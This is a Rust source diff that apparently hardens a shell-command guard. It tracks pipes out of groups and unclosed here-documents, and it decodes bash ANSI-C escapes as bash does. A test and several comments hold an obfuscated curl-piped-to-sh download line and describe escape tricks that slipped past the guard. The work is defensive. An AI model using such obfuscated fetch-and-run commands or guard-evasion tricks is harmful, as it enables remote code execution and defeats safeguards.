@@ -109,14 +109,33 @@ pub(crate) struct Command {
     pub(crate) words: Vec<Word>,
     /// What it prints goes into the next command through a pipe.
     pub(crate) piped: bool,
+    /// It stands in a group (`( ... )`, `{ ...; }`) whose output goes into a
+    /// pipe or a redirection: the index of the command that reads it, or of
+    /// the redirection, a command with no words.
+    pub(crate) group_into: Option<usize>,
     /// It sends what it prints to a file (`/dev/null` is none).
     pub(crate) writes_file: bool,
     /// The files it writes: the targets of `>`, `>>`, `>|`, `&>`, `&>>`,
     /// `<>` and of a `>&` that names no descriptor (`/dev/null` too).
     pub(crate) writes: Vec<Word>,
+    /// It adds to a file it writes (`>>`, `&>>`) and keeps what it held.
+    pub(crate) appends: bool,
+    /// What it prints on its output goes somewhere else than its output: a
+    /// redirection of descriptor 1 (`>`, `1>`, `&>`, `>&`) to a file that is
+    /// not `/dev/null` or to another descriptor (`>&2`, `1>&2`, `>
+    /// /dev/stderr`). A pipe after it then gets none of it.
+    pub(crate) stdout_away: bool,
+    /// What it prints on its output goes nowhere: descriptor 1 sent to
+    /// `/dev/null` (`>/dev/null`, `&>/dev/null`) or closed (`>&-`). A pipe
+    /// after it then gets none of it either.
+    pub(crate) stdout_null: bool,
     /// Text it reads on its input from the line itself: a here-document's
     /// body, a here-string's word.
     pub(crate) inputs: Vec<String>,
+    /// For each of [`Self::inputs`], in order: the shell expands it (a
+    /// here-document whose delimiter is not quoted, a here-string with an
+    /// expansion), so a `$NAME` in it is the variable's value.
+    pub(crate) inputs_expand: Vec<bool>,
     /// The files it reads on its input: the targets of `<` and `<>`.
     pub(crate) reads: Vec<Word>,
     /// What ends the command in front of it. Two operators with no command
@@ -137,6 +156,36 @@ pub(crate) struct Line {
     /// The lists assigned to an array (`a=(...)`), as written: words a
     /// later command may run.
     pub(crate) arrays: Vec<String>,
+    /// The here-documents the text ends without closing: the delimiter, and
+    /// the index of the command that reads it. The shell takes the body to
+    /// the end of the text and runs the line.
+    left_open: Vec<(String, usize)>,
+}
+
+/// `text` with the here-documents it leaves open closed at its end, as the
+/// shell reads it, when one of them goes on through a pipe (`cat <<EOF |
+/// sh` and no `EOF`): the syntax tree reads no pipe there. `None` for any
+/// other text.
+pub(crate) fn piped_here_document_closed(text: &str) -> Option<String> {
+    if !text.contains("<<") {
+        return None;
+    }
+    let line = read_line(text);
+    let piped = line.left_open.iter().any(|(_, reader)| {
+        line.commands
+            .get(*reader)
+            .is_some_and(|command| command.piped || command.group_into.is_some())
+    });
+    piped.then(|| {
+        let mut closed = text.to_string();
+        for (delimiter, _) in line.left_open {
+            if !closed.ends_with('\n') {
+                closed.push('\n');
+            }
+            closed.push_str(&delimiter);
+        }
+        closed
+    })
 }
 
 /// Read `text` as the shell reads a command line.
@@ -151,6 +200,8 @@ pub(crate) fn read_line(text: &str) -> Line {
         heredocs: Vec::new(),
         joint: Joint::Start,
         in_double: false,
+        groups: Vec::new(),
+        closed: None,
     };
     lexer.run();
     lexer.line
@@ -208,6 +259,10 @@ struct Lexer {
     joint: Joint,
     /// The reading is inside a double quote.
     in_double: bool,
+    /// Where each group still open starts, as an index into the commands.
+    groups: Vec<usize>,
+    /// The group closed last, while nothing was read after it.
+    closed: Option<(usize, usize)>,
 }
 
 impl Lexer {
@@ -281,6 +336,11 @@ impl Lexer {
         if !command.words.is_empty() || command.redirected || !command.inputs.is_empty() {
             command.piped = piped;
             command.after = self.joint;
+            // Redirections with no command, right after a group: the
+            // group's own (`{ ...; } 2>&1 |`, `( ... ) > file`).
+            if command.words.is_empty() {
+                self.group_output_to_next();
+            }
             self.line.commands.push(command);
             self.joint = next;
         } else {
@@ -306,7 +366,7 @@ impl Lexer {
                 }
                 '&' if self.peek(1) == Some('>') => {
                     self.end_word();
-                    self.redirection();
+                    self.redirection(None);
                 }
                 '&' => {
                     if self.peek(1) == Some('&') {
@@ -323,6 +383,7 @@ impl Lexer {
                         self.at += 2;
                     } else {
                         self.end_command(true, Joint::Tight);
+                        self.group_output_to_next();
                         self.at += if self.peek(1) == Some('&') { 2 } else { 1 };
                     }
                 }
@@ -330,15 +391,17 @@ impl Lexer {
                 '(' | ')' => {
                     let next = if c == '(' { Joint::Tight } else { Joint::Loose };
                     self.end_command(false, next);
+                    self.group(c == '(');
                     self.at += 1;
                 }
                 '<' | '>' if self.peek(1) == Some('(') => self.process_substitution(),
                 '<' | '>' => {
-                    self.drop_descriptor();
-                    self.redirection();
+                    let descriptor = self.drop_descriptor();
+                    self.redirection(descriptor);
                 }
                 '{' | '}' if self.word.is_none() && self.reserved_brace(c) => {
                     self.end_command(false, Joint::Tight);
+                    self.group(c == '{');
                     self.at += 1;
                 }
                 // A `#` where a word starts opens a comment to the end of
@@ -356,6 +419,27 @@ impl Lexer {
             }
         }
         self.end_command(false, Joint::Start);
+    }
+
+    /// A group opens or closes at the command to be read next.
+    fn group(&mut self, opens: bool) {
+        let at = self.line.commands.len();
+        if opens {
+            self.groups.push(at);
+        } else {
+            self.closed = self.groups.pop().map(|from| (from, at));
+        }
+    }
+
+    /// A `|` or a redirection was read: when it stands right after a group,
+    /// what the group's commands print goes to the command read next.
+    fn group_output_to_next(&mut self) {
+        let next = self.line.commands.len();
+        if let Some((from, to)) = self.closed.take().filter(|(_, to)| *to == next) {
+            for command in &mut self.line.commands[from..to] {
+                command.group_into.get_or_insert(next);
+            }
+        }
     }
 
     /// A `{` or `}` standing alone where a word starts: a brace group's.
@@ -586,6 +670,9 @@ impl Lexer {
         let word = self.word.get_or_insert_with(Word::default);
         word.quoted = true;
         let start = word.marks.len();
+        // A NUL ends the string to bash: what follows it up to the closing
+        // quote is no part of the word.
+        let mut ended = false;
         while let Some(&c) = self.chars.get(self.at) {
             self.at += 1;
             match c {
@@ -593,10 +680,12 @@ impl Lexer {
                 '\\' => {
                     let (decoded, used) = ansi_c_escape(&self.chars[self.at..]);
                     self.at += used;
-                    if let Some(decoded) = decoded {
+                    ended |= ansi_c_string_ends_at(decoded);
+                    if let Some(decoded) = decoded.filter(|_| !ended) {
                         word.push(decoded, Mark::Plain);
                     }
                 }
+                _ if ended => {}
                 _ => word.push(c, Mark::Plain),
             }
         }
@@ -634,22 +723,25 @@ impl Lexer {
         self.line.arrays.push(inner);
     }
 
-    /// The digits right before a redirection name a descriptor, not a word.
-    fn drop_descriptor(&mut self) {
+    /// The digits right before a redirection name a descriptor, not a word:
+    /// the descriptor, when they do.
+    fn drop_descriptor(&mut self) -> Option<String> {
         let descriptor = self.word.as_ref().is_some_and(|word| {
             !word.text.is_empty()
                 && word.is_plain()
                 && word.text.chars().all(|c| c.is_ascii_digit())
         });
         if descriptor {
-            self.word = None;
             self.braces = 0;
+            self.word.take().map(|word| word.text)
         } else {
             self.end_word();
+            None
         }
     }
 
-    fn redirection(&mut self) {
+    /// One redirection; `descriptor` the one written before it, if any.
+    fn redirection(&mut self, descriptor: Option<String>) {
         const OPERATORS: &[&str] = &[
             "<<<", "<<-", "&>>", "<<", "<>", "<&", ">>", ">|", ">&", "&>", "<", ">",
         ];
@@ -668,6 +760,26 @@ impl Lexer {
         }
         let target = self.target_word();
         let to_a_file = target.text != "/dev/null";
+        // Descriptor 1, what a pipe after the command reads: by default for
+        // `>` and its kind, and always for `&>`.
+        let of_the_output = matches!(operator, "&>" | "&>>")
+            || (operator.starts_with('>') && descriptor.as_deref().is_none_or(|d| d == "1"));
+        if of_the_output {
+            let to_a_descriptor =
+                target.text == "-" || target.text.chars().all(|c| c.is_ascii_digit());
+            // `>&-` closes it: nothing printed goes anywhere.
+            let away = if operator == ">&" && to_a_descriptor {
+                target.text != "1" && target.text != "-"
+            } else {
+                to_a_file
+            };
+            self.command.stdout_away |= away;
+            self.command.stdout_null |= if operator == ">&" && to_a_descriptor {
+                target.text == "-"
+            } else {
+                !to_a_file
+            };
+        }
         match operator {
             "<<" | "<<-" => self.heredocs.push(Heredoc {
                 command: self.line.commands.len(),
@@ -675,7 +787,10 @@ impl Lexer {
                 strip_tabs: operator == "<<-",
                 expands: !target.quoted,
             }),
-            "<<<" => self.command.inputs.push(target.text),
+            "<<<" => {
+                self.command.inputs_expand.push(target.has(Mark::Expansion));
+                self.command.inputs.push(target.text);
+            }
             "<" => self.command.reads.push(target),
             "<>" => {
                 self.command.writes_file |= to_a_file;
@@ -683,6 +798,7 @@ impl Lexer {
                 self.command.reads.push(target);
             }
             ">" | ">>" | ">|" | "&>" | "&>>" => {
+                self.command.appends |= operator.ends_with(">>");
                 self.command.writes_file |= to_a_file;
                 self.command.writes.push(target);
             }
@@ -721,6 +837,7 @@ impl Lexer {
     fn read_heredocs(&mut self) {
         for heredoc in std::mem::take(&mut self.heredocs) {
             let mut body = String::new();
+            let mut ended = false;
             while self.at < self.chars.len() {
                 let end = self.chars[self.at..]
                     .iter()
@@ -734,18 +851,26 @@ impl Lexer {
                     line.as_str()
                 };
                 if compared == heredoc.delimiter {
+                    ended = true;
                     break;
                 }
                 body.push_str(&line);
                 body.push('\n');
             }
+            if !ended {
+                self.line
+                    .left_open
+                    .push((heredoc.delimiter, heredoc.command));
+            }
             if heredoc.expands {
                 self.line.nested.extend(substitutions_in(&body));
             }
-            match self.line.commands.get_mut(heredoc.command) {
-                Some(command) => command.inputs.push(body),
-                None => self.command.inputs.push(body),
-            }
+            let command = match self.line.commands.get_mut(heredoc.command) {
+                Some(command) => command,
+                None => &mut self.command,
+            };
+            command.inputs_expand.push(heredoc.expands);
+            command.inputs.push(body);
         }
     }
 }
@@ -1021,11 +1146,20 @@ impl OpenParens {
 /// the character it stands for (none for `\c` at the end) and how many
 /// characters it used. Shared with the guard's own word reading
 /// (`threats::shell_tokens`), so both decode `$'\151nnerwarden'` alike.
+///
+/// An octal escape keeps the low eight bits of its value, as bash keeps
+/// them: `$'\543'` is `c` (0o543 is 0x163), and `$'\543url'` is the word
+/// `curl` to the shell. Read whole, it was U+0163, a name no program has,
+/// so `$'\543url' -s URL | $'\563h'` was not a download run by a shell
+/// (measured 2026-12-21 on 1.6.20). An escape that stands for a NUL (`\0`, `\400`,
+/// `\x00`, `\u0000`, `\c@`) is given as `'\0'`: bash ends the string there
+/// and drops the rest of it up to the closing quote, and so must every
+/// reader ([`ansi_c_string_ends_at`]).
 pub(crate) fn ansi_c_escape(chars: &[char]) -> (Option<char>, usize) {
     let Some(&first) = chars.first() else {
         return (Some('\\'), 0);
     };
-    let digits = |radix: u32, max: usize, skip: usize| {
+    let digits = |radix: u32, max: usize, skip: usize, mask: u32| {
         let taken: String = chars[skip..]
             .iter()
             .take(max)
@@ -1033,6 +1167,7 @@ pub(crate) fn ansi_c_escape(chars: &[char]) -> (Option<char>, usize) {
             .collect();
         let value = u32::from_str_radix(&taken, radix)
             .ok()
+            .map(|value| value & mask)
             .and_then(char::from_u32);
         (value, skip + taken.chars().count())
     };
@@ -1045,19 +1180,27 @@ pub(crate) fn ansi_c_escape(chars: &[char]) -> (Option<char>, usize) {
         'r' => (Some('\r'), 1),
         't' => (Some('\t'), 1),
         'v' => (Some('\u{b}'), 1),
-        '0'..='7' => digits(8, 3, 0),
-        'x' => match digits(16, 2, 1) {
+        '0'..='7' => digits(8, 3, 0, 0xFF),
+        'x' => match digits(16, 2, 1, 0xFF) {
             (Some(c), used) => (Some(c), used),
             (None, _) => (Some('x'), 1),
         },
-        'u' => digits(16, 4, 1),
-        'U' => digits(16, 8, 1),
+        'u' => digits(16, 4, 1, u32::MAX),
+        'U' => digits(16, 8, 1, u32::MAX),
         'c' => match chars.get(1) {
             Some(c) => (char::from_u32(u32::from(*c) & 0x1f), 2),
             None => (None, 1),
         },
         other => (Some(other), 1),
     }
+}
+
+/// Whether a character [`ansi_c_escape`] decoded ends the `$'...'` string
+/// it is in: a NUL does, to bash. `$'ab\0cd'ef` is the word `abef`
+/// (measured on bash 5.2, 2026-12-21): the rest of the string is dropped,
+/// and the text after its closing quote is still the same word.
+pub(crate) fn ansi_c_string_ends_at(decoded: Option<char>) -> bool {
+    decoded == Some('\0')
 }
 
 #[cfg(test)]
@@ -1341,5 +1484,44 @@ mod tests {
             [vec!["/a"], vec!["c"], vec![], vec![], vec!["/dev/null"]]
         );
         assert!(line.commands[1].writes_file);
+    }
+
+    /// bash keeps the low eight bits of an octal escape and ends a `$'...'`
+    /// string at a NUL (measured on bash 5.2, 2026-12-21: `$'\543'` is `c`,
+    /// `$'ab\0cd'ef` is `abef`, `$'\400'` and `$'\c@x'` are nothing).
+    ///
+    /// FAILS ON REVERT: the octal escape was read whole, U+0163, so
+    /// `$'\543url'` named no program, and the text after a NUL stayed in
+    /// the word.
+    #[test]
+    fn an_ansi_c_string_reads_as_bash_reads_it() {
+        assert_eq!(ansi_c_escape(&['5', '4', '3']), (Some('c'), 3));
+        assert_eq!(ansi_c_escape(&['5', '6', '3', 'h']), (Some('s'), 3));
+        assert_eq!(ansi_c_escape(&['1', '4', '3']), (Some('c'), 3));
+        assert_eq!(ansi_c_escape(&['4', '0', '0']), (Some('\0'), 3));
+        assert_eq!(ansi_c_escape(&['x', '6', '3']), (Some('c'), 3));
+        assert!(ansi_c_string_ends_at(ansi_c_escape(&['0']).0));
+        assert!(ansi_c_string_ends_at(ansi_c_escape(&['x', '0', '0']).0));
+        assert!(ansi_c_string_ends_at(
+            ansi_c_escape(&['u', '0', '0', '0', '0']).0
+        ));
+        assert!(ansi_c_string_ends_at(ansi_c_escape(&['c', '@']).0));
+        let line = read_line("$'\\543url' -s https://example.com/p | $'\\563h'");
+        let programs: Vec<&str> = line
+            .commands
+            .iter()
+            .map(|command| command.words[0].text.as_str())
+            .collect();
+        assert_eq!(programs, ["curl", "sh"]);
+        for (written, word) in [
+            ("$'ab\\0cd'", "ab"),
+            ("$'ab\\0cd'ef", "abef"),
+            ("$'ab\\x00\\x63d'", "ab"),
+            ("$'\\400sh'", ""),
+            ("$'\\c@x'y", "y"),
+        ] {
+            let line = read_line(&format!("echo {written}"));
+            assert_eq!(line.commands[0].words[1].text, word, "{written}");
+        }
     }
 }
